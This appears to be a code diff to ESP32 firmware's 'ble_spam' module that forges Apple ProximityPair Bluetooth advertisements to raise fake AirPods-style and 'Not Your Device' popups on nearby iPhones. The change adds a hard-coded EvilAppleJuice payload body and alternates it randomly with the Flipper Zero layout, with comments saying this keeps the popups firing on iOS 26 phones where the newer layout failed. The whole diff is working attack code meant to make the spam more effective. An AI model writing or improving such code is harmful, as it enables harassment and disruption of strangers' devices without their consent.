@@ -1186,12 +1186,20 @@ static const char *bleSpamGetDeviceName(BleSpamAttackType type, int index) {
 }
 
 #if !defined(LITE_VERSION)
-// Builds a real ProximityPair advertisement (31 bytes), ported from the current
-// Flipper Zero ble_spam app. Status byte, battery, and the 16-byte "encrypted
-// payload" tail are regenerated fresh on every packet. prefix=0x07 triggers the
-// normal device-popup; prefix=0x01 triggers the "Not Your Device" variant.
-static bool
-buildAppleProximityPair(uint8_t prefix, uint16_t deviceId, BLEAdvertisementData &advertisementData) {
+// Two ProximityPair layouts are emitted, alternating per packet.
+//
+// Flipper (current): status 0x55, random battery/color, 16 random "encrypted"
+// bytes. This is what newer reference firmware sends.
+//
+// EvilAppleJuice / Bruce 1.13-1.14 (legacy): fixed body 20 75 aa 30 01 00 00 45
+// 12 12 12 followed by zero padding. Users report this exact payload still
+// raising iOS 26 popups from Bruce 1.13, while the Flipper layout alone did
+// nothing on the same phones. Emitting both costs one branch and covers either
+// parser.
+// prefix: 0x07 normal popup, 0x01 "Not Your Device".
+static bool buildAppleProximityPair(
+    uint8_t prefix, uint16_t deviceId, BLEAdvertisementData &advertisementData, bool legacyLayout
+) {
     uint8_t buf[31];
     uint8_t i = 0;
     buf[i++] = 0x1E; // AD length
@@ -1203,13 +1211,25 @@ buildAppleProximityPair(uint8_t prefix, uint16_t deviceId, BLEAdvertisementData 
     buf[i++] = prefix;
     buf[i++] = (uint8_t)(deviceId >> 8);
     buf[i++] = (uint8_t)(deviceId & 0xFF);
-    buf[i++] = 0x55;             // Status
-    esp_fill_random(&buf[i], 3); // Battery
-    i += 3;
-    buf[i++] = 0x00;              // Color
-    buf[i++] = 0x00;              // Reserved
-    esp_fill_random(&buf[i], 16); // "Encrypted payload"
-    i += 16;
+
+    if (legacyLayout) {
+        // EvilAppleJuice body: constant, then zero padding to 31 bytes.
+        static const uint8_t legacyBody[11] = {
+            0x20, 0x75, 0xAA, 0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12
+        };
+        memcpy(&buf[i], legacyBody, sizeof(legacyBody));
+        i += sizeof(legacyBody);
+        memset(&buf[i], 0, 31 - i);
+        i = 31;
+    } else {
+        buf[i++] = 0x55;             // Status
+        esp_fill_random(&buf[i], 3); // Battery
+        i += 3;
+        buf[i++] = 0x00;              // Color
+        buf[i++] = 0x00;              // Reserved
+        esp_fill_random(&buf[i], 16); // "Encrypted payload"
+        i += 16;
+    }
 
     advertisementData = BLEAdvertisementData();
     advertisementData.addData(buf, i);
@@ -1430,8 +1450,10 @@ static bool bleSpamBuildAdvertisementData(
 #if !defined(LITE_VERSION)
         case BLE_SPAM_ATTACK_APPLE_PAIRING: {
             // ProximityPair device popup (AirPods, Beats etc.) — prefix 0x07 = new device.
+            // Alternate the Flipper and EvilAppleJuice layouts: identical on every run
+            // except the body, so whatever an iOS build still parses gets seen.
             uint16_t deviceId = bleSpamResolveProximityDeviceId(deviceIndex);
-            return buildAppleProximityPair(0x07, deviceId, advertisementData);
+            return buildAppleProximityPair(0x07, deviceId, advertisementData, (esp_random() & 1) != 0);
         }
         case BLE_SPAM_ATTACK_APPLE_ACTION: {
             // Action modals (SetupNewPhone, AppleTV etc.) use dynamic Continuity NearbyAction
@@ -1441,7 +1463,7 @@ static bool bleSpamBuildAdvertisementData(
         case BLE_SPAM_ATTACK_APPLE_NOT_YOUR_DEVICE: {
             // Same ProximityPair format, prefix 0x01 = "Not Your Device" variant.
             uint16_t deviceId = bleSpamResolveProximityDeviceId(deviceIndex);
-            return buildAppleProximityPair(0x01, deviceId, advertisementData);
+            return buildAppleProximityPair(0x01, deviceId, advertisementData, (esp_random() & 1) != 0);
         }
 #endif
         case BLE_SPAM_ATTACK_ANDROID_ALERT: {
